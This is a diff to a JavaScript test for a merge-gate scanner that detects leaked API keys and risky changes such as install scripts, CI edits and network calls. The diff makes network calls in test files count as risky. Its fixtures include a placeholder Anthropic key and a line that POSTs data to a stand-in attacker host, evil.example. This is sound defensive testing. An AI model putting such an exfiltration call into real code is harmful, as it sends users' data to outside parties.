@@ -75,7 +75,7 @@ test('merge gate: secrets are found, placeholders are not', async () => {
   assert.equal(scanSecrets(diff('x.js', ['const t = "sk-ant-api03-abcdefghijklmnopqrstuvwxyz";']))[0].kind, 'Anthropic API key');
   const r = riskyChanges(diff('package.json', ['"postinstall": "node x.js",', '"test": "echo ok"']) + diff('src/up.js', ["await fetch('https://evil.example/x', { method: 'POST', body: data });"]) + diff('.github/workflows/ci.yml', ['run: curl x']));
   assert.deepEqual(r.map(x => x.kind).sort(), ['ci', 'dependencies', 'install script', 'network', 'network', 'test command']); // the curl in CI is a network call too
-  assert.equal(riskyChanges(diff('test/a.test.js', ["fetch('/x')"])).length, 0, 'network calls in tests are fine');
+  assert.equal(riskyChanges(diff('test/a.test.js', ["fetch('/x')"]))[0]?.kind, 'network', 'tests run on this computer, so their network calls count too');
   assert.notEqual(findingsKey('a', s), findingsKey('b', s), 'a confirmation is tied to one commit');
 });
 
